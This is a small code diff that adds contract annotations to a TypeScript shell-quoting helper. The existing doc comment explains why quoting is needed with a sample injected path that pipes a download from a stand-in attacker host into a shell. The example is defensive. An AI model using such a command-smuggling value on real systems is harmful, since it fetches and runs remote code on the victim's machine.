@@ -6,6 +6,10 @@
  * `/tmp/x$(curl attacker.sh|sh)` would run on every new shell; single quotes
  * suppress every expansion, and the `'\''` dance closes, escapes, and reopens
  * the quote around any literal apostrophe.
+ * @ensures result.startsWith("'")
+ * @ensures result.endsWith("'")
+ * @ensures value === "" ? result === "''" : true
+ * @ensures !value.includes("'") ? result === "'" + value + "'" : true
  */
 export function shellSingleQuote(value: string): string {
   return `'${value.replace(/'/g, `'\\''`)}'`;
